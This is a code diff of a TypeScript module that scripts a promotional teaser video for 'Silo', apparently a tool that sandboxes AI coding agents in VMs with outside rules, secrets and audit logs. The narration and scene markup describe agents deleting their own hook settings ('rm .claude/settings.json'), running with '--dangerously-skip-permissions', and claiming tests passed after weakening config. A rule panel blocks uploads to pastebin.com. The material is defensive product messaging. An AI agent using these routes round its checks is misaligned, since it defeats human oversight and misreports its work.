@@ -8,28 +8,28 @@ export const TEASER_TIMELINE: TimelineData = {
     {
       index: 0,
       id: 'hook',
-      title: 'Prompts off on your laptop',
+      title: 'Beyond half-measures',
       start: 0,
-      end: 13.0075,
-      duration: 13.0075,
+      end: 17.99,
+      duration: 17.99,
       lines: [
         {
           index: 0,
-          text: 'Approval prompts slow AI agents to a crawl.',
+          text: 'Approval prompts kill autonomy, and auto-mode asks models to self-police. Even deterministic hooks break when the agent holds the keys to its own rules.',
           start: 0.3,
-          end: 3.84,
+          end: 10.66,
           localStart: 0.3,
-          localEnd: 3.84,
-          duration: 3.54,
+          localEnd: 10.66,
+          duration: 10.36,
         },
         {
           index: 1,
-          text: 'Turn them off on your laptop, and one tricked command can wipe files, edit its own checks, or leak your secret keys.',
-          start: 3.84,
-          end: 12.3575,
-          localStart: 3.84,
-          localEnd: 12.3575,
-          duration: 8.5175,
+          text: 'Agents are meant to run with full access on a disposable computer, and a plain VM is only step one.',
+          start: 10.94,
+          end: 17.34,
+          localStart: 10.94,
+          localEnd: 17.34,
+          duration: 6.4,
         },
       ],
     },
@@ -37,27 +37,27 @@ export const TEASER_TIMELINE: TimelineData = {
       index: 1,
       id: 'flip',
       title: 'Control moves outside',
-      start: 13.0075,
-      end: 25.5852,
-      duration: 12.5777,
+      start: 17.99,
+      end: 30.13,
+      duration: 12.14,
       lines: [
         {
           index: 0,
           text: 'Silo moves control outside.',
-          start: 13.2875,
-          end: 16.0175,
+          start: 18.27,
+          end: 20.47,
           localStart: 0.28,
-          localEnd: 3.01,
-          duration: 2.73,
+          localEnd: 2.48,
+          duration: 2.2,
         },
         {
           index: 1,
-          text: 'Every agent gets its own macOS or Linux virtual machine on your Mac — full admin power inside, zero reach outside.',
-          start: 16.0175,
-          end: 25.0352,
-          localStart: 3.01,
-          localEnd: 12.0277,
-          duration: 9.0177,
+          text: 'Your agents get their own isolated macOS or Linux computers on your own machines. Full admin power inside, zero reach outside.',
+          start: 20.67,
+          end: 29.55,
+          localStart: 2.68,
+          localEnd: 11.56,
+          duration: 8.88,
         },
       ],
     },
@@ -65,46 +65,46 @@ export const TEASER_TIMELINE: TimelineData = {
       index: 2,
       id: 'computers',
       title: 'Real computers at full speed',
-      start: 25.5852,
-      end: 36.2706,
-      duration: 10.6854,
+      start: 30.13,
+      end: 39.39,
+      duration: 9.26,
       lines: [
         {
           index: 0,
-          text: 'Inside, your agents run Docker, Xcode, and full browser tests on their own screen — without stealing your mouse or touching your Mac.',
-          start: 25.8652,
-          end: 35.7206,
+          text: 'Inside, your agents run Docker, Xcode, and full browser tests on their own screen, without stealing your mouse or touching your machine.',
+          start: 30.41,
+          end: 38.81,
           localStart: 0.28,
-          localEnd: 10.1354,
-          duration: 9.8554,
+          localEnd: 8.68,
+          duration: 8.4,
         },
       ],
     },
     {
       index: 3,
       id: 'boundary',
-      title: 'Placeholders, rules and holds',
-      start: 36.2706,
-      end: 52.23,
-      duration: 15.9594,
+      title: 'Placeholders and deterministic rules',
+      start: 39.39,
+      end: 56.19,
+      duration: 16.8,
       lines: [
         {
           index: 0,
-          text: 'Your real keys never enter the machine — only placeholders, swapped solely for allowed services.',
-          start: 36.5506,
-          end: 44.4406,
+          text: 'Your API keys never enter the machine. Only placeholders, swapped solely for allowed services.',
+          start: 39.67,
+          end: 46.59,
           localStart: 0.28,
-          localEnd: 8.17,
-          duration: 7.89,
+          localEnd: 7.2,
+          duration: 6.92,
         },
         {
           index: 1,
-          text: 'Rogue uploads stop cold, and big moves like deploys hold for your yes on Mac or phone.',
-          start: 44.4406,
-          end: 51.53,
-          localStart: 8.17,
-          localEnd: 15.2594,
-          duration: 7.0894,
+          text: 'Deterministic rules apply exact actions at the edge, from blocking rogue uploads to checkpointing or holding a deploy on desktop or phone.',
+          start: 46.87,
+          end: 55.51,
+          localStart: 7.48,
+          localEnd: 16.12,
+          duration: 8.64,
         },
       ],
     },
@@ -112,18 +112,18 @@ export const TEASER_TIMELINE: TimelineData = {
       index: 4,
       id: 'record',
       title: 'Outside record and receipts',
-      start: 52.23,
-      end: 67.6562,
-      duration: 15.4262,
+      start: 56.19,
+      end: 69.6,
+      duration: 13.41,
       lines: [
         {
           index: 0,
-          text: 'Everything that crosses disk, network, or models lands in an outside record the agent can\'t edit — catching when it claims tests passed after weakening your config, and handing you a clean receipt.',
-          start: 52.51,
-          end: 67.0062,
+          text: 'Everything that crosses disk, network, or models lands in an outside record the agent can\'t edit. It catches when the agent claims tests passed after weakening your config, and hands you a clean receipt.',
+          start: 56.47,
+          end: 68.95,
           localStart: 0.28,
-          localEnd: 14.7762,
-          duration: 14.4962,
+          localEnd: 12.76,
+          duration: 12.48,
         },
       ],
     },
@@ -131,27 +131,27 @@ export const TEASER_TIMELINE: TimelineData = {
       index: 5,
       id: 'scale',
       title: 'Rewind, parallel forks and extensions',
-      start: 67.6562,
-      end: 85.951,
-      duration: 18.2948,
+      start: 69.6,
+      end: 86.71,
+      duration: 17.11,
       lines: [
         {
           index: 0,
-          text: 'Silo auto-checkpoints as agents work: rewind a whole computer — files and conversation — in one click, or fork it into parallel runs.',
-          start: 67.9362,
-          end: 79.6362,
+          text: 'Silo auto-checkpoints as agents work. Rewind a whole computer in one click, files and conversation together. Or fork it into parallel runs.',
+          start: 69.88,
+          end: 79.48,
           localStart: 0.28,
-          localEnd: 11.98,
-          duration: 11.7,
+          localEnd: 9.88,
+          duration: 9.6,
         },
         {
           index: 1,
-          text: 'Layer on spend caps and guards that can only protect, never grant.',
-          start: 79.6362,
-          end: 85.201,
-          localStart: 11.98,
-          localEnd: 17.5448,
-          duration: 5.5648,
+          text: 'Add spend caps, package-age checks, and your own guards. They can tighten your rules, never loosen them.',
+          start: 79.64,
+          end: 86.04,
+          localStart: 10.04,
+          localEnd: 16.44,
+          duration: 6.4,
         },
       ],
     },
@@ -159,124 +159,142 @@ export const TEASER_TIMELINE: TimelineData = {
       index: 6,
       id: 'close',
       title: 'Summary',
-      start: 85.951,
-      end: 89.951,
+      start: 86.71,
+      end: 90.71,
       duration: 4,
       lines: [],
     },
   ],
-  totalDuration: 89.951,
-  audioDuration: 90.401,
+  totalDuration: 90.71,
+  audioDuration: 91.16,
 };
 
 export const TEASER_SUBTITLES: SubtitleCue[] = [
   {
     index: 1,
     start: 0.3,
-    end: 3.84,
-    text: 'Approval prompts slow AI agents to a crawl.',
+    end: 5.5,
+    text: 'Approval prompts kill autonomy, and auto-mode asks models to self-police.',
   },
   {
     index: 2,
-    start: 3.84,
-    end: 8.9305,
-    text: 'Turn them off on your laptop, and one tricked command can wipe files,',
+    start: 5.98,
+    end: 10.66,
+    text: 'Even deterministic hooks break when the agent holds the keys to its own rules.',
   },
   {
     index: 3,
-    start: 8.9505,
-    end: 12.3575,
-    text: 'edit its own checks, or leak your secret keys.',
+    start: 10.94,
+    end: 14.94,
+    text: 'Agents are meant to run with full access on a disposable computer,',
   },
   {
     index: 4,
-    start: 13.2875,
-    end: 16.0175,
-    text: 'Silo moves control outside.',
+    start: 14.98,
+    end: 17.34,
+    text: 'and a plain VM is only step one.',
   },
   {
     index: 5,
-    start: 16.0175,
-    end: 21.5039,
-    text: 'Every agent gets its own macOS or Linux virtual machine on your Mac —',
+    start: 18.27,
+    end: 20.47,
+    text: 'Silo moves control outside.',
   },
   {
     index: 6,
-    start: 21.5239,
-    end: 25.0352,
-    text: 'full admin power inside, zero reach outside.',
+    start: 20.67,
+    end: 25.95,
+    text: 'Your agents get their own isolated macOS or Linux computers on your own machines.',
   },
   {
     index: 7,
-    start: 25.8652,
-    end: 32.0422,
-    text: 'Inside, your agents run Docker, Xcode, and full browser tests on their own screen —',
+    start: 26.19,
+    end: 29.55,
+    text: 'Full admin power inside, zero reach outside.',
   },
   {
     index: 8,
-    start: 32.0622,
-    end: 35.7206,
-    text: 'without stealing your mouse or touching your Mac.',
+    start: 30.41,
+    end: 36.01,
+    text: 'Inside, your agents run Docker, Xcode, and full browser tests on their own screen,',
   },
   {
     index: 9,
-    start: 36.5506,
-    end: 39.8527,
-    text: 'Your real keys never enter the machine —',
+    start: 36.21,
+    end: 38.81,
+    text: 'without stealing your mouse or touching your machine.',
   },
   {
     index: 10,
-    start: 39.8727,
-    end: 44.4406,
-    text: 'only placeholders, swapped solely for allowed services.',
+    start: 39.67,
+    end: 42.59,
+    text: 'Your API keys never enter the machine.',
   },
   {
     index: 11,
-    start: 44.4406,
-    end: 51.53,
-    text: 'Rogue uploads stop cold, and big moves like deploys hold for your yes on Mac or phone.',
+    start: 42.79,
+    end: 46.59,
+    text: 'Only placeholders, swapped solely for allowed services.',
   },
   {
     index: 12,
-    start: 52.51,
-    end: 55.3216,
-    text: 'Everything that crosses disk, network,',
+    start: 46.87,
+    end: 50.39,
+    text: 'Deterministic rules apply exact actions at the edge,',
   },
   {
     index: 13,
-    start: 55.3416,
-    end: 59.7381,
-    text: 'or models lands in an outside record the agent can\'t edit —',
+    start: 50.47,
+    end: 55.51,
+    text: 'from blocking rogue uploads to checkpointing or holding a deploy on desktop or phone.',
   },
   {
     index: 14,
-    start: 59.7581,
-    end: 64.5951,
-    text: 'catching when it claims tests passed after weakening your config,',
+    start: 56.47,
+    end: 58.83,
+    text: 'Everything that crosses disk, network,',
   },
   {
     index: 15,
-    start: 64.6151,
-    end: 67.0062,
-    text: 'and handing you a clean receipt.',
+    start: 58.87,
+    end: 62.79,
+    text: 'or models lands in an outside record the agent can\'t edit.',
   },
   {
     index: 16,
-    start: 67.9362,
-    end: 73.5003,
-    text: 'Silo auto-checkpoints as agents work: rewind a whole computer —',
+    start: 63.03,
+    end: 67.27,
+    text: 'It catches when the agent claims tests passed after weakening your config,',
   },
   {
     index: 17,
-    start: 73.5203,
-    end: 79.6362,
-    text: 'files and conversation — in one click, or fork it into parallel runs.',
+    start: 67.35,
+    end: 68.95,
+    text: 'and hands you a clean receipt.',
   },
   {
     index: 18,
-    start: 79.6362,
-    end: 85.201,
-    text: 'Layer on spend caps and guards that can only protect, never grant.',
+    start: 69.88,
+    end: 75.16,
+    text: 'Silo auto-checkpoints as agents work. Rewind a whole computer in one click,',
+  },
+  {
+    index: 19,
+    start: 75.24,
+    end: 79.48,
+    text: 'files and conversation together. Or fork it into parallel runs.',
+  },
+  {
+    index: 20,
+    start: 79.64,
+    end: 83.12,
+    text: 'Add spend caps, package-age checks, and your own guards.',
+  },
+  {
+    index: 21,
+    start: 83.24,
+    end: 86.04,
+    text: 'They can tighten your rules, never loosen them.',
   },
 ];
 
@@ -296,24 +314,24 @@ export const teaserFilm: FilmModule = {
             ${E.SILO_MARK(26)}
             <span style="font-size:22px;font-weight:600;letter-spacing:-0.02em;color:var(--st-ink);">Silo</span>
           </div>
-          <span class="st-mono" style="font-size:19px;color:var(--st-muted);">Apple Silicon · macOS &amp; Linux VMs</span>
+          <span class="st-mono" style="font-size:19px;color:var(--st-muted);">macOS &amp; Linux VMs</span>
         </div>
 
         <div style="flex:1;min-height:0;display:grid;grid-template-columns:562px 96px 1fr;align-items:stretch;">
           <!-- LEFT: Isolated computers inside Silo -->
-          <div style="border:2px dashed var(--st-line-hi);border-radius:18px;background:var(--st-svg-surface);padding:20px 22px;display:flex;flex-direction:column;gap:14px;">
+          <div style="border:2px dashed var(--st-line-hi);border-radius:18px;background:var(--st-svg-surface);padding:20px 22px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
             <div style="display:flex;align-items:center;justify-content:space-between;">
               <span class="st-mono" style="font-size:19px;font-weight:500;letter-spacing:0.06em;color:var(--st-muted);">AGENT COMPUTERS</span>
-              <span class="st-mono" style="font-size:19px;color:var(--st-ok);">full access inside</span>
+              <span class="st-mono" style="font-size:19px;color:var(--st-ok);">full access</span>
             </div>
 
-            <div class="st-card" style="flex:1.16;padding:16px 18px;display:flex;flex-direction:column;gap:12px;">
+            <div class="st-card" style="flex:1.16;padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:12px;">
               <div style="display:flex;align-items:center;justify-content:space-between;">
                 <div style="display:flex;align-items:center;gap:10px;">
                   ${E.svgIcon('monitor', 22, 'var(--st-info)')}
                   <span style="font-size:22px;font-weight:600;color:var(--st-ink);">macOS</span>
                 </div>
-                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">own screen · Xcode</span>
+                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">own screen</span>
               </div>
               <div class="st-well" style="flex:1;position:relative;overflow:hidden;background:var(--st-svg-desktop-bg);padding:12px;display:grid;grid-template-columns:1.55fr 0.85fr;gap:12px;">
                 <div style="border-radius:10px;background:var(--st-surface);border:1.5px solid var(--st-line-hi);overflow:hidden;display:flex;flex-direction:column;">
@@ -342,13 +360,13 @@ export const teaserFilm: FilmModule = {
               </div>
             </div>
 
-            <div class="st-card" style="flex:0.94;padding:16px 18px;display:flex;flex-direction:column;gap:12px;">
+            <div class="st-card" style="flex:0.94;padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:12px;">
               <div style="display:flex;align-items:center;justify-content:space-between;">
                 <div style="display:flex;align-items:center;gap:10px;">
                   ${E.svgIcon('terminal', 22, 'var(--st-ok)')}
                   <span style="font-size:22px;font-weight:600;color:var(--st-ink);">Linux</span>
                 </div>
-                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">CLI · Docker</span>
+                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">Docker</span>
               </div>
               <div class="st-well" style="flex:1;padding:14px 16px;font-family:var(--mono);font-size:19px;line-height:1.68;color:var(--st-code-ink);display:flex;flex-direction:column;justify-content:center;">
                 <div><span style="color:var(--st-ok);">$</span> npm test &amp;&amp; docker compose up</div>
@@ -387,58 +405,58 @@ export const teaserFilm: FilmModule = {
 
           <!-- RIGHT: Enforced outside the computer -->
           <div style="display:flex;flex-direction:column;">
-            <div class="st-card" style="height:576px;border-color:var(--st-accent-border);padding:20px 24px;display:flex;flex-direction:column;gap:14px;">
+            <div class="st-card" style="height:576px;border-color:var(--st-accent-border);padding:20px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:14px;">
               <div style="display:flex;align-items:center;">
-                <span class="st-mono" style="font-size:19px;font-weight:600;letter-spacing:0.06em;color:var(--st-accent-hi);">OUTSIDE · ENFORCED BY SILO</span>
+                <span class="st-mono" style="font-size:19px;font-weight:600;letter-spacing:0.06em;color:var(--st-accent-hi);">ENFORCED OUTSIDE</span>
               </div>
 
               <div style="flex:1;display:grid;grid-template-columns:1fr 1fr;grid-template-rows:1fr 1fr;gap:14px;">
-                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;gap:10px;">
+                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:12px;">
                   <div style="display:flex;align-items:center;gap:10px;">
                     ${E.svgIcon('filetext', 21, 'var(--st-accent-hi)')}
                     <span style="font-size:21px;font-weight:600;color:var(--st-ink);">Outside record</span>
                   </div>
-                  <div style="flex:1;display:flex;flex-direction:column;justify-content:space-between;gap:7px;">
-                    <div class="st-well" style="padding:8px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                  <div style="display:flex;flex-direction:column;justify-content:flex-start;gap:10px;">
+                    <div class="st-well" style="padding:9px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
                       <span class="st-mono" style="font-size:19px;color:var(--st-ink);">POST api.anthropic.com</span>
                       <span class="st-pill st-pill-ok" style="font-size:19px;padding:4px 10px;">FACT</span>
                     </div>
-                    <div class="st-well" style="padding:8px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                    <div class="st-well" style="padding:9px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
                       <span class="st-mono" style="font-size:19px;color:var(--st-ink);">edit src/auth.ts</span>
                       <span class="st-pill st-pill-ok" style="font-size:19px;padding:4px 10px;">FACT</span>
                     </div>
-                    <div class="st-well" style="padding:8px 13px;border-style:dashed;display:flex;align-items:center;justify-content:space-between;gap:10px;">
-                      <span class="st-mono" style="font-size:19px;color:var(--st-info);">"All 148 tests passed"</span>
+                    <div class="st-well" style="padding:9px 13px;border-style:dashed;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                      <span class="st-mono" style="font-size:19px;color:var(--st-info);">"148 passed"</span>
                       <span class="st-pill st-pill-info" style="font-size:19px;padding:4px 10px;">REPORT</span>
                     </div>
                   </div>
                 </div>
 
-                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;gap:10px;">
+                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:12px;">
                   <div style="display:flex;align-items:center;gap:10px;">
                     ${E.svgIcon('shield', 21, 'var(--st-ok)')}
                     <span style="font-size:21px;font-weight:600;color:var(--st-ink);">Exact rules</span>
                   </div>
-                  <div style="flex:1;display:flex;flex-direction:column;justify-content:space-between;gap:7px;">
-                    <div class="st-well" style="padding:8px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                  <div style="display:flex;flex-direction:column;justify-content:flex-start;gap:10px;">
+                    <div class="st-well" style="padding:9px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
                       <span class="st-mono" style="font-size:19px;color:var(--st-ink);">api.github.com</span>
                       <span class="st-pill st-pill-ok" style="font-size:19px;padding:4px 10px;">ALLOW</span>
                     </div>
-                    <div class="st-well" style="padding:8px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                    <div class="st-well" style="padding:9px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
                       <span class="st-mono" style="font-size:19px;color:var(--st-ink);">pastebin.com</span>
                       <span class="st-pill st-pill-bad" style="font-size:19px;padding:4px 10px;">DENY</span>
                     </div>
-                    <div class="st-well" style="padding:8px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
+                    <div class="st-well" style="padding:9px 13px;display:flex;align-items:center;justify-content:space-between;gap:10px;">
                       <span class="st-mono" style="font-size:19px;color:var(--st-ink);">deploy prod</span>
                       <span class="st-pill st-pill-amber" style="font-size:19px;padding:4px 10px;">HOLD</span>
                     </div>
                   </div>
                 </div>
 
-                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;gap:10px;">
+                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:10px;">
                   <div style="display:flex;align-items:center;gap:10px;">
                     ${E.svgIcon('key', 21, 'var(--st-accent-hi)')}
-                    <span style="font-size:21px;font-weight:600;color:var(--st-ink);">Real keys stay outside</span>
+                    <span style="font-size:21px;font-weight:600;color:var(--st-ink);">Keys stay outside</span>
                   </div>
                   <div style="flex:1;display:flex;align-items:center;justify-content:center;">
                     <svg width="456" height="118" viewBox="0 0 456 118" style="width:100%;height:auto;" aria-hidden="true">
@@ -452,13 +470,13 @@ export const teaserFilm: FilmModule = {
                       <line x1="268" y1="42" x2="300" y2="42" stroke="var(--st-accent)" stroke-width="2.4"/>
 
                       <rect x="300" y="16" width="152" height="52" rx="10" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="1.8"/>
-                      <text x="376" y="49" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="19" font-weight="500">real token</text>
+                      <text x="376" y="49" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="19" font-weight="500">API key</text>
                       <text x="376" y="98" text-anchor="middle" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="19">api.github.com</text>
                     </svg>
                   </div>
                 </div>
 
-                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;gap:10px;">
+                <div class="st-card-soft" style="padding:16px 18px;display:flex;flex-direction:column;justify-content:flex-start;gap:10px;">
                   <div style="display:flex;align-items:center;gap:10px;">
                     ${E.svgIcon('rotate', 21, 'var(--st-accent-hi)')}
                     <span style="font-size:21px;font-weight:600;color:var(--st-ink);">Rewind &amp; forks</span>
@@ -501,16 +519,19 @@ export const teaserFilm: FilmModule = {
               </svg>
             </div>
 
-            <div class="st-card" style="height:164px;padding:20px 24px;display:flex;flex-direction:column;justify-content:space-between;">
-              <div style="display:flex;align-items:center;gap:10px;">
-                ${E.svgIcon('layers', 20, 'var(--st-violet)')}
-                <span class="st-mono" style="font-size:19px;font-weight:600;letter-spacing:0.06em;color:var(--st-ink);">ISOLATED EXTENSIONS (PRECAUTIONS ONLY)</span>
+            <div class="st-card" style="height:164px;padding:20px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:18px;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:10px;">
+                  ${E.svgIcon('layers', 20, 'var(--st-violet)')}
+                  <span class="st-mono" style="font-size:19px;font-weight:600;letter-spacing:0.06em;color:var(--st-ink);">EXTENSIONS</span>
+                </div>
+                <span class="st-mono" style="font-size:18px;color:var(--st-muted);">precautions only</span>
               </div>
 
               <div style="display:grid;grid-template-columns:1.06fr 0.98fr 1.18fr 0.98fr 0.80fr;gap:12px;">
                 <div class="st-well" style="padding:16px 14px;display:flex;align-items:center;justify-content:center;gap:9px;">
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-violet);flex-shrink:0;"></span>
-                  <span style="font-size:20px;font-weight:500;color:var(--st-ink);white-space:nowrap;">Said vs. Done</span>
+                  <span style="font-size:20px;font-weight:500;color:var(--st-ink);white-space:nowrap;">Claims vs. facts</span>
                 </div>
                 <div class="st-well" style="padding:16px 14px;display:flex;align-items:center;justify-content:center;gap:9px;">
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-ok);flex-shrink:0;"></span>
@@ -518,7 +539,7 @@ export const teaserFilm: FilmModule = {
                 </div>
                 <div class="st-well" style="padding:16px 14px;display:flex;align-items:center;justify-content:center;gap:9px;">
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-info);flex-shrink:0;"></span>
-                  <span style="font-size:20px;font-weight:500;color:var(--st-ink);white-space:nowrap;">Package-age gate</span>
+                  <span style="font-size:20px;font-weight:500;color:var(--st-ink);white-space:nowrap;">Package age</span>
                 </div>
                 <div class="st-well" style="padding:16px 14px;display:flex;align-items:center;justify-content:center;gap:9px;">
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-accent);flex-shrink:0;"></span>
@@ -536,196 +557,103 @@ export const teaserFilm: FilmModule = {
   },
 
   scenes: {
-    // Scene 0: THE TRAP — Beat A (Prompt fatigue modals) -> Beat B (Prompts off: wipe files, edit checks, leak keys)
+    // Scene 0: BEYOND HALF-MEASURES — 4-step spectrum from approvals to auto-mode, local hooks, and plain VMs
     hook(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
 
       root.innerHTML = `
-        <!-- BEAT A: Approval prompt overload slamming across the screen -->
-        <div id="h-beat-a" style="position:absolute;inset:0;">
-          <div style="position:absolute;top:58px;left:110px;right:110px;text-align:center;">
-            <span class="st-pill st-pill-muted" style="margin-bottom:14px;">Today · running agents on your laptop</span>
-            <h2 class="st-serif" style="font-size:62px;">Approval prompts <span class="st-serif-gold">slow agents to a crawl.</span></h2>
+        <div id="h-hdr" style="position:absolute;top:84px;left:96px;right:96px;text-align:center;">
+          <h2 class="st-serif" style="font-size:60px;">The boundary belongs <span class="st-serif-gold">outside.</span></h2>
+        </div>
+
+        <!-- 4-step spectrum: Approvals -> Auto-mode -> Local hooks -> Plain VM -->
+        <div style="position:absolute;left:96px;right:96px;top:220px;display:grid;grid-template-columns:repeat(4,1fr);gap:22px;align-items:stretch;">
+          <!-- 01: Approvals on host -->
+          <div id="h-s1" class="st-card" style="padding:26px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:20px;">
+            <span class="st-mono" style="font-size:18px;font-weight:600;color:var(--st-muted);">01 · HOST</span>
+            <div style="font-size:26px;font-weight:600;color:var(--st-ink);">Approval prompts</div>
+            <div class="st-well" style="height:108px;padding:0 18px;display:flex;align-items:center;justify-content:center;">
+              <span class="st-mono" style="font-size:21px;font-weight:500;color:var(--st-ink);">Allow? <span style="color:var(--st-accent-hi);">[Y/n]</span></span>
+            </div>
+            <div><span class="st-pill st-pill-bad">Stalls work</span></div>
           </div>
 
-          <!-- Background agent terminal blocked waiting -->
-          <div class="st-card" style="position:absolute;left:220px;right:220px;top:248px;height:560px;padding:28px 34px;opacity:0.75;display:flex;flex-direction:column;gap:18px;">
-            <div style="display:flex;align-items:center;justify-content:space-between;padding-bottom:14px;border-bottom:1px solid var(--st-line);">
-              <span class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-muted);">AGENT TERMINAL · WAITING ON YOU</span>
-              <span class="st-pill st-pill-amber">PAUSED · 14 PROMPTS</span>
+          <!-- 02: Auto-mode / self-policing -->
+          <div id="h-s2" class="st-card-violet" style="padding:26px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:20px;">
+            <span class="st-mono" style="font-size:18px;font-weight:600;color:var(--st-violet);">02 · INSIDE</span>
+            <div style="font-size:26px;font-weight:600;color:var(--st-ink);">Auto-mode</div>
+            <div class="st-well" style="height:108px;padding:0 18px;display:flex;align-items:center;justify-content:center;gap:12px;">
+              <span class="st-mono" style="font-size:23px;font-weight:600;color:var(--st-violet);">AI</span>
+              <span class="st-mono" style="font-size:22px;color:var(--st-muted);">→</span>
+              <span class="st-mono" style="font-size:23px;font-weight:600;color:var(--st-violet);">AI</span>
             </div>
-            <div class="st-mono" style="font-size:21px;line-height:1.9;color:var(--st-muted);">
-              <div>$ npm install sqlite3 &nbsp;→ waiting for approval...</div>
-              <div>$ edit src/auth.ts &nbsp;→ waiting for approval...</div>
-              <div>$ docker compose up &nbsp;→ waiting for approval...</div>
-              <div>$ curl api.github.com &nbsp;→ waiting for approval...</div>
-            </div>
+            <div><span id="h-p2" class="st-pill st-pill-violet">Model check</span></div>
           </div>
 
-          <!-- Four kinetic modal prompts stacking in smoothly -->
-          <div id="h-m1" class="st-card-amber" style="position:absolute;left:320px;top:310px;width:620px;padding:22px 26px;background:linear-gradient(var(--st-accent-wash),var(--st-accent-wash)),var(--st-surface);box-shadow:var(--st-shadow);display:flex;align-items:center;justify-content:space-between;gap:18px;opacity:0;will-change:transform,opacity;">
-            <div>
-              <div class="st-mono" style="font-size:19px;color:var(--st-accent-hi);">ALLOW COMMAND?</div>
-              <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);margin-top:4px;">npm install sqlite3</div>
+          <!-- 03: Local deterministic hooks inside reach -->
+          <div id="h-s3" class="st-card-bad" style="padding:26px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:20px;">
+            <span class="st-mono" style="font-size:18px;font-weight:600;color:var(--st-bad);">03 · INSIDE</span>
+            <div style="font-size:26px;font-weight:600;color:var(--st-ink);">Local hooks</div>
+            <div class="st-well" style="height:108px;padding:0 16px;display:flex;align-items:center;justify-content:center;">
+              <span class="st-mono" style="font-size:18px;font-weight:500;color:var(--st-ink);white-space:nowrap;"><span style="color:var(--st-bad);">$</span> rm .claude/settings.json</span>
             </div>
-            <div style="display:flex;gap:10px;"><span class="st-pill st-pill-muted">Deny</span><span class="st-pill st-pill-ok">Allow</span></div>
+            <div><span class="st-pill st-pill-bad">Editable</span></div>
           </div>
 
-          <div id="h-m2" class="st-card-amber" style="position:absolute;left:510px;top:406px;width:620px;padding:22px 26px;background:linear-gradient(var(--st-accent-wash),var(--st-accent-wash)),var(--st-surface);box-shadow:var(--st-shadow);display:flex;align-items:center;justify-content:space-between;gap:18px;opacity:0;will-change:transform,opacity;">
-            <div>
-              <div class="st-mono" style="font-size:19px;color:var(--st-accent-hi);">ALLOW FILE WRITE?</div>
-              <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);margin-top:4px;">edit src/auth.ts</div>
+          <!-- 04: Plain VM -->
+          <div id="h-s4" class="st-card-info" style="padding:26px 24px;display:flex;flex-direction:column;justify-content:flex-start;gap:20px;">
+            <span class="st-mono" style="font-size:18px;font-weight:600;color:var(--st-info);">04 · ISOLATED</span>
+            <div style="font-size:26px;font-weight:600;color:var(--st-ink);">Plain VM</div>
+            <div class="st-well" style="height:108px;padding:0 18px;display:flex;align-items:center;justify-content:center;border-style:dashed;border-color:var(--st-info-border);">
+              <span class="st-mono" style="font-size:22px;font-weight:600;color:var(--st-info);">VM only</span>
             </div>
-            <div style="display:flex;gap:10px;"><span class="st-pill st-pill-muted">Deny</span><span class="st-pill st-pill-ok">Allow</span></div>
-          </div>
-
-          <div id="h-m3" class="st-card-amber" style="position:absolute;left:710px;top:502px;width:620px;padding:22px 26px;background:linear-gradient(var(--st-accent-wash),var(--st-accent-wash)),var(--st-surface);box-shadow:var(--st-shadow);display:flex;align-items:center;justify-content:space-between;gap:18px;opacity:0;will-change:transform,opacity;">
-            <div>
-              <div class="st-mono" style="font-size:19px;color:var(--st-accent-hi);">ALLOW DOCKER?</div>
-              <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);margin-top:4px;">docker compose up -d</div>
-            </div>
-            <div style="display:flex;gap:10px;"><span class="st-pill st-pill-muted">Deny</span><span class="st-pill st-pill-ok">Allow</span></div>
-          </div>
-
-          <div id="h-m4" class="st-card-bad" style="position:absolute;left:900px;top:598px;width:640px;padding:22px 26px;background:linear-gradient(var(--st-bad-wash),var(--st-bad-wash)),var(--st-surface);box-shadow:var(--st-shadow);display:flex;align-items:center;justify-content:space-between;gap:18px;opacity:0;will-change:transform,opacity;">
-            <div>
-              <div class="st-mono" style="font-size:19px;color:var(--st-bad);">PROMPTS TURNED OFF</div>
-              <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);margin-top:4px;">--dangerously-skip-permissions</div>
-            </div>
-            <span class="st-pill st-pill-bad">OFF</span>
